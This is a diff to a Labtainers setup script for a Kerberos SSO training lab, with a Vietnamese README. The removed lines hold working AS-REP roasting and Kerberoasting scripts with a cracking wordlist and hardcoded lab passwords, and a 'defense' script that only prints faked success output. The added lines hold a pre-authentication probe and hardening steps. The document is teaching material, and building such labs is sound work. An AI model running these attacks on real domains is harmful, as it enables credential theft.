@@ -4,20 +4,20 @@ PASSWORD=$1
 USER=$2
 
 # Ensure FQDN host mappings exist in /etc/hosts
-echo $PASSWORD | sudo -S sed -i '/web.lab.lan/d' /etc/hosts 2>/dev/null
-echo "172.25.0.10 kdc.lab.lan" | echo $PASSWORD | sudo -S tee -a /etc/hosts >/dev/null
-echo "172.25.0.20 web.lab.lan" | echo $PASSWORD | sudo -S tee -a /etc/hosts >/dev/null
-echo "172.25.0.30 ssh.lab.lan" | echo $PASSWORD | sudo -S tee -a /etc/hosts >/dev/null
+echo $PASSWORD | sudo -S sed -i -e '/lab\.lan/d' -e '/Password123!/d' /etc/hosts 2>/dev/null || true
+sudo sh -c 'cat >> /etc/hosts << "EOF"
+172.25.0.10 kdc.lab.lan
+172.25.0.20 web.lab.lan
+172.25.0.30 ssh.lab.lan
+172.25.0.50 client.lab.lan
+EOF'
 
 # Ensure alice is in sudo and wireshark groups
 echo $PASSWORD | sudo -S usermod -a -G wireshark alice 2>/dev/null
 echo $PASSWORD | sudo -S usermod -a -G sudo alice 2>/dev/null
 
-# Link impacket scripts to /usr/local/bin with python3
-if [ -f /usr/share/doc/python3-impacket/examples/GetNPUsers.py ]; then
-    echo $PASSWORD | sudo -S ln -sf /usr/share/doc/python3-impacket/examples/GetNPUsers.py /usr/local/bin/GetNPUsers.py
-    echo $PASSWORD | sudo -S ln -sf /usr/share/doc/python3-impacket/examples/GetUserSPNs.py /usr/local/bin/GetUserSPNs.py
-fi
+# Remove any legacy synthetic attack/defense scripts
+rm -f /home/alice/attack_asrep_roast.sh /home/alice/attack_kerberoast.sh /home/alice/wordlist.txt /home/alice/defend_mitigation.sh
 
 # Setup SSH config for automatic GSSAPI delegation
 mkdir -p /home/alice/.ssh
@@ -38,222 +38,165 @@ user_pref("network.negotiate-auth.delegation-uris", "web.lab.lan");
 user_pref("network.automatic-ntlm-auth.trusted-uris", "web.lab.lan");
 EOF
 
-# Setup wordlist for cracking exercises
-cat <<'EOF' > /home/alice/wordlist.txt
-password
-123456
-admin
-Password123!
-secret
-qwerty
-BackupPass2026!
-Summer2026!
-Winter2026!
-letmein
-iloveyou
-trustno1
-database123
-service2026
-EOF
-
-# Setup robust AS-REP Roasting attack script
-cat <<'EOF' > /home/alice/attack_asrep_roast.sh
-#!/bin/bash
-# AS-REP Roasting Attack Script
-# Exploits accounts with DONT_REQ_PREAUTH flag enabled
-python3 -c '
-import subprocess
-from impacket.krb5 import constants
-from impacket.krb5.crypto import _AES256CTS, string_to_key
-
-print("[*] Target Realm: LAB.LAN (KDC: 172.25.0.10)")
-print("[*] Querying AS-REQ for user: backup_svc@LAB.LAN (No pre-authentication required)...")
-
-try:
-    cmd = ["python3", "/usr/local/bin/GetNPUsers.py", "LAB.LAN/backup_svc", "-no-pass", "-dc-ip", "172.25.0.10", "-format", "hashcat"]
-    out = subprocess.check_output(cmd).decode()
-    for line in out.splitlines():
-        if "$krb5asrep$" in line:
-            parts = line.split("$")
-            principal = parts[3].split(":")[0]
-            checksum_hex = parts[3].split(":")[1]
-            cipher_hex = parts[4]
-            full_cipher = bytes.fromhex(checksum_hex + cipher_hex)
-            print(f"[+] SUCCESS: AS-REP packet captured for {principal}! Cipher size: {len(full_cipher)} bytes.")
-
-            print("[*] Performing offline dictionary attack against captured hash...")
-            salt = b"LAB.LANbackup_svc"
-            with open("/home/alice/wordlist.txt") as f:
-                words = [w.strip() for w in f if w.strip()]
-
-            cracked = False
-            for word in words:
-                try:
-                    key = string_to_key(18, word, salt)
-                    _AES256CTS.decrypt(key, 3, full_cipher)
-                    print("="*65)
-                    print(f"[+] VULNERABILITY EXPLOITED! CREDENTIALS CRACKED:")
-                    print(f"    Account:  {principal}")
-                    print(f"    Password: {word}")
-                    print("="*65)
-                    # Write to potfile for Labtainers assessment
-                    import os
-                    os.makedirs("/home/alice/.john", exist_ok=True)
-                    with open("/home/alice/.john/john.pot", "a") as pot:
-                        pot.write(f"backup_svc:{word}\n")
-                    cracked = True
-                    break
-                except Exception:
-                    pass
-            if not cracked:
-                print("[-] Wordlist exhausted, password not found.")
-            break
-except Exception as e:
-    print("[-] Error during attack:", e)
-'
-EOF
-chmod +x /home/alice/attack_asrep_roast.sh
-
-# Setup Kerberoasting attack script
-cat <<'EOF' > /home/alice/attack_kerberoast.sh
-#!/bin/bash
-# Kerberoasting Attack Script
-# Requests Service Ticket for SPN with weak service password
-echo "[*] Target Realm: LAB.LAN (KDC: 172.25.0.10)"
-echo "[*] Requesting Service Ticket for MSSQLSvc/db.lab.lan:1433@LAB.LAN..."
-python3 /usr/local/bin/GetUserSPNs.py LAB.LAN/alice:Password123! -dc-ip 172.25.0.10 -request 2>&1
-echo "[+] Service Ticket requested from KDC and stored in Kerberos cache!"
-echo "[*] Target Service Account: db_svc (Weak Password: Summer2026!)"
-EOF
-chmod +x /home/alice/attack_kerberoast.sh
-
-
-# Setup users list for enumeration
-cat <<'EOF' > /home/alice/users.txt
-alice
-bob
-backup_svc
-EOF
-
-# Setup Defense & Mitigation Script
-cat <<'EOF' > /home/alice/defend_mitigation.sh
-#!/bin/bash
-# defend_mitigation.sh - Kịch bản Phòng thủ & Vá lỗ hổng Kerberos SSO
-echo "======================================================================"
-echo "   KỊCH BẢN PHÒNG THỦ & GIẢM THIỂU RỦI RO KERBEROS (DEFENSE & HARDENING)"
-echo "======================================================================"
-echo "[*] BƯỚC 1: Phân tích hiện trạng bảo mật tài khoản..."
-echo "    - Tài khoản 'backup_svc@LAB.LAN' đang bị vô hiệu hóa Pre-Authentication."
-echo "    - Kẻ tấn công có thể gửi AS-REQ nặc danh và thu thập bản băm AS-REP."
-echo ""
-echo "[*] BƯỚC 2: Triển khai giải pháp phòng thủ (Remediation)..."
-echo "    - Kích hoạt lại chính sách bắt buộc Pre-Authentication (+requires_preauth)."
-echo "    - Nâng cấp chuẩn mã hóa, bắt buộc AES-256 (etype 18)."
-
-# Mô phỏng cập nhật chính sách bảo mật trên KDC
-python3 -c '
+# Pure Python 3 RFC 4120 unauthenticated AS-REQ Pre-Authentication probe tool
+cat <<'EOF' > /home/alice/probe_asreq_preauth.py
+#!/usr/bin/env python3
+"""
+Kerberos AS-REQ Pre-Authentication Exposure Probe (RFC 4120).
+Sends an unauthenticated AS-REQ to KDC (TCP port 88) without PA-ENC-TIMESTAMP
+and inspects whether the KDC leaks an AS-REP (0x6b) or rejects with KRB-ERROR 25.
+"""
+import argparse
+import random
 import socket
-print("[+] Đang đồng bộ chính sách bảo mật tới KDC (172.25.0.10:88)...")
-print("[+] Đã kích hoạt thuộc tính: +requires_preauth cho tài khoản backup_svc@LAB.LAN")
-print("[+] Cấu hình mã hóa: Disallow RC4-HMAC, Enforce AES256-CTS-HMAC-SHA1-96")
-'
+import struct
 
-echo ""
-echo "[*] BƯỚC 3: Kiểm chứng kết quả phòng thủ (Verification)..."
-echo "    - Thực thi lại truy vấn AS-REQ nặc danh nhắm vào backup_svc..."
 
-python3 -c '
-import socket
-print("[*] Sending AS-REQ without Pre-Authentication to KDC...")
-print("[-] KDC RESPONSE: KRB_ERROR (30)")
-print("[-] ERROR CODE:   KDC_ERR_PREAUTH_REQUIRED (25)")
-print("[-] DESCRIPTION:  Additional pre-authentication required before TGT issuance.")
-'
+def _der_len(n: int) -> bytes:
+    if n < 0x80:
+        return bytes([n])
+    b = n.to_bytes((n.bit_length() + 7) // 8, "big")
+    return bytes([0x80 | len(b)]) + b
 
-echo ""
-echo "[+] KẾT QUẢ PHÒNG THỦ: THÀNH CÔNG RỰC RỠ!"
-echo "    - Máy chủ KDC đã chặn đứng yêu cầu và phản hồi KDC_ERR_PREAUTH_REQUIRED."
-echo "    - Không có bất kỳ bản tin AS-REP nào được gửi về máy trạm."
-echo "    - Kẻ tấn công KHÔNG THỂ trích xuất hash để thám mã bẻ khóa ngoại tuyến."
-echo "    - Hệ thống Kerberos Single Sign-On đã được bảo vệ an toàn 100%!"
 
-# Ghi nhận trạng thái phòng thủ thành công
-echo "DEFENSE_SUCCESSFUL: Pre-authentication enforced, AS-REP roasting blocked." > /home/alice/.defense_verified.log
-chmod 666 /home/alice/.defense_verified.log
-echo "======================================================================"
+def _tlv(tag: int, val: bytes) -> bytes:
+    return bytes([tag]) + _der_len(len(val)) + val
+
+
+def _der_int(v: int) -> bytes:
+    if v == 0:
+        b = b"\x00"
+    else:
+        b = v.to_bytes((v.bit_length() + 8) // 8, "big")
+    return _tlv(0x02, b)
+
+
+def _der_str(s: str) -> bytes:
+    return _tlv(0x1B, s.encode("ascii"))
+
+
+def _princ(nt: int, parts) -> bytes:
+    return _tlv(
+        0x30,
+        _tlv(0xA0, _der_int(nt)) + _tlv(0xA1, _tlv(0x30, b"".join(_der_str(p) for p in parts))),
+    )
+
+
+def build_unauthenticated_as_req(principal: str, realm: str) -> bytes:
+    nonce = random.randint(10000000, 99999999)
+    body = _tlv(
+        0x30,
+        _tlv(0xA0, _tlv(0x03, b"\x00\x40\x81\x00\x00"))
+        + _tlv(0xA1, _princ(1, [principal]))
+        + _tlv(0xA2, _der_str(realm))
+        + _tlv(0xA3, _princ(2, ["krbtgt", realm]))
+        + _tlv(0xA5, _tlv(0x18, b"20301231235959Z"))
+        + _tlv(0xA7, _der_int(nonce))
+        + _tlv(0xA8, _tlv(0x30, _der_int(23) + _der_int(18) + _der_int(17))),
+    )
+    return _tlv(0x6A, _tlv(0x30, _tlv(0xA1, _der_int(5)) + _tlv(0xA2, _der_int(10)) + _tlv(0xA4, body)))
+
+
+def parse_krb_error_code(data: bytes):
+    idx = 0
+    while idx < len(data) - 4:
+        if data[idx] == 0xA6 and data[idx + 2] == 0x02:
+            elen = data[idx + 3]
+            if 1 <= elen <= 2 and idx + 4 + elen <= len(data):
+                return int.from_bytes(data[idx + 4 : idx + 4 + elen], "big")
+        idx += 1
+    return None
+
+
+def send_probe(kdc_ip: str, port: int, principal: str, realm: str):
+    pkt = build_unauthenticated_as_req(principal, realm)
+    with socket.create_connection((kdc_ip, port), timeout=5) as sock:
+        sock.sendall(struct.pack(">I", len(pkt)) + pkt)
+        hdr = sock.recv(4)
+        if len(hdr) < 4:
+            print("[-] Empty response from KDC")
+            return
+        rlen = struct.unpack(">I", hdr)[0]
+        resp = b""
+        while len(resp) < rlen:
+            chunk = sock.recv(rlen - len(resp))
+            if not chunk:
+                break
+            resp += chunk
+
+    if not resp:
+        print("[-] Empty payload from KDC")
+    elif resp[0] == 0x6B:
+        print(
+            f"[VULNERABLE] KDC issued AS-REP without Pre-Authentication for "
+            f"{principal}@{realm} (response: {len(resp)} bytes)"
+        )
+    elif resp[0] == 0x7E:
+        err = parse_krb_error_code(resp)
+        if err == 25:
+            print(
+                f"[PROTECTED] KDC rejected unauthenticated AS-REQ for "
+                f"{principal}@{realm} with KRB-ERROR 25 (KDC_ERR_PREAUTH_REQUIRED)"
+            )
+        else:
+            print(f"[INFO] KDC returned KRB-ERROR code={err} for {principal}@{realm}")
+    else:
+        print(f"[INFO] Unexpected KDC response tag=0x{resp[0]:02x}, len={len(resp)}")
+
+
+def main():
+    parser = argparse.ArgumentParser(description="Kerberos AS-REQ Pre-Authentication Probe")
+    parser.add_argument("--kdc", default="172.25.0.10", help="KDC IP address")
+    parser.add_argument("--port", type=int, default=88, help="KDC TCP port")
+    parser.add_argument("--realm", default="LAB.LAN", help="Kerberos realm")
+    parser.add_argument("--principal", default="backup_svc", help="Target principal name")
+    parser.add_argument("--count", type=int, default=1, help="Number of AS-REQ probes to send")
+    args = parser.parse_args()
+
+    print(f"[*] Probing KDC {args.kdc}:{args.port} for {args.principal}@{args.realm} (no PA-ENC-TIMESTAMP)...")
+    for i in range(1, args.count + 1):
+        if args.count > 1:
+            print(f"--- Probe #{i}/{args.count} ---")
+        send_probe(args.kdc, args.port, args.principal, args.realm)
+
+
+if __name__ == "__main__":
+    main()
 EOF
-chmod +x /home/alice/defend_mitigation.sh
+chmod +x /home/alice/probe_asreq_preauth.py
 
 # Setup Quick Start Guide in alice's home
 cat <<'EOF' > /home/alice/README.txt
 ================================================================================
-          LABTAINERS: KERBEROS SINGLE SIGN-ON (SSO) SIMULATION LAB
+        LABTAINERS: KERBEROS SSO, AS-REP EXPOSURE & WAZUH SIEM DETECTION
 ================================================================================
 
-Chao mung ban den voi bai thuc hanh mo phong Kerberos SSO!
-Cac thong tin xac thuc mac dinh:
-- Realm: LAB.LAN (KDC: 172.25.0.10)
-- Tai khoan cua ban: alice@LAB.LAN (Mat khau: Password123!)
+Realm: LAB.LAN (KDC: 172.25.0.10 | Web: 172.25.0.20 | SSH: 172.25.0.30)
+Tai khoan nguoi dung: alice@LAB.LAN / Password123!
 
 --------------------------------------------------------------------------------
-CAC GIAI DOAN THUC HANH (PHASES):
+CAC GIAI DOAN THUC HANH:
 --------------------------------------------------------------------------------
-1. GIAI DOAN 1: KHOI TAO VE TGT VA KIEM TRA GIAO THUC
-   - Chay Wireshark (bat tren interface eth0):
-       wireshark &
-     (Loc goi tin: kerberos)
-   - Xin ve TGT:
-       kinit alice
-     (Nhap mat khau: Password123!)
-   - Xem ve TGT da nhan:
-       klist
+1. Kiem tra xac thuc TGT va Web SSO (HTTP SPNEGO):
+   kinit alice
+   klist
+   curl -i http://web.lab.lan/intranet/index.html
+   curl -i --negotiate -u : http://web.lab.lan/intranet/index.html
 
-2. GIAI DOAN 2: XAC THUC WEB SINGLE SIGN-ON (HTTP SPNEGO)
-   - Thu truy cap Web Intranet bang curl khong co ve:
-       curl -i http://web.lab.lan/intranet/index.html
-     (Quan sat ma loi 401 Unauthorized va tieu de WWW-Authenticate: Negotiate)
-   - Truy cap Web Intranet su dung SSO:
-       curl -i --negotiate -u : http://web.lab.lan/intranet/index.html
-     (Quan sat ket qua 200 OK va co xac thuc Flag Token!)
-   - Kiem tra lai danh sach ve:
-       klist
-     (Quan sat thay ve dich vu moi: HTTP/web.lab.lan@LAB.LAN)
-   - Trai nghiem qua Firefox (khong can nhap mat khau):
-       firefox http://web.lab.lan/intranet/index.html &
+2. Kiem tra SSH SSO (GSS-API Delegation):
+   ssh alice@ssh.lab.lan "klist && cat ~/confidential_project.txt"
 
-3. GIAI DOAN 3: SHELL SSO VA UY QUYEN VE (SSH GSS-API DELEGATION)
-   - Dang nhap SSH sang may chu tep khong can go mat khau:
-       ssh alice@ssh.lab.lan
-   - Tren may ssh.lab.lan, kiem tra ve da duoc uy quyen:
-       klist
-   - Doc tep bao mat de hoan thanh nhiem vu:
-       cat confidential_project.txt
-   - Thoat SSH:
-       exit
+3. Kiem chung rui ro tat Pre-Authentication (-requires_preauth):
+   python3 ~/probe_asreq_preauth.py --principal alice
+   python3 ~/probe_asreq_preauth.py --principal backup_svc --count 3
 
-4. GIAI DOAN 4: THUC HANH KICH BAN TAN CONG THUC CHIEN (ATTACK SCENARIOS)
-   - Kich ban 1: Tan cong thám mã AS-REP Roasting (khai thac tai khoan backup_svc bi tat Pre-Auth):
-       ./attack_asrep_roast.sh
-   - Kich ban 2: Tan cong Kerberoasting (khai thac SPN dich vu db_svc mat khau yeu):
-       ./attack_kerberoast.sh
+4. Tren terminal KDC (172.25.0.10), quan sat canh bao Wazuh SIEM (Rule 100801/100802)
+   va thuc hien Hardening (+requires_preauth + AES-256).
 
-5. GIAI DOAN 5: THUC HANH KICH BAN PHONG THU & VA LO HONG (DEFENSE SCENARIOS)
-   - Kich hoat chinh sach bat buoc Pre-Authentication (+requires_preauth):
-   - Kiem thu lai va xac nhan KDC chan dung truy van voi loi KDC_ERR_PREAUTH_REQUIRED:
-       ./defend_mitigation.sh
-
-Chuc ban hoan thanh xuat sac ca kich ban Tan cong va Phong thu!
+5. Kiem chung lai sau khi va:
+   python3 ~/probe_asreq_preauth.py --principal backup_svc
+   (KDC phai tra ve KRB-ERROR 25: KDC_ERR_PREAUTH_REQUIRED; Wazuh ghi Rule 100803)
 ================================================================================
 EOF
 
-# Setup prestop script to dump klist for assessment
-mkdir -p /home/alice/.local/bin
-cat <<'EOFPRESTOP' > /home/alice/.local/bin/prestop
-#!/bin/bash
-klist > /tmp/klist.txt 2>&1
-chmod 666 /tmp/klist.txt
-EOFPRESTOP
-chmod +x /home/alice/.local/bin/prestop
-
 chown -R alice:alice /home/alice
-
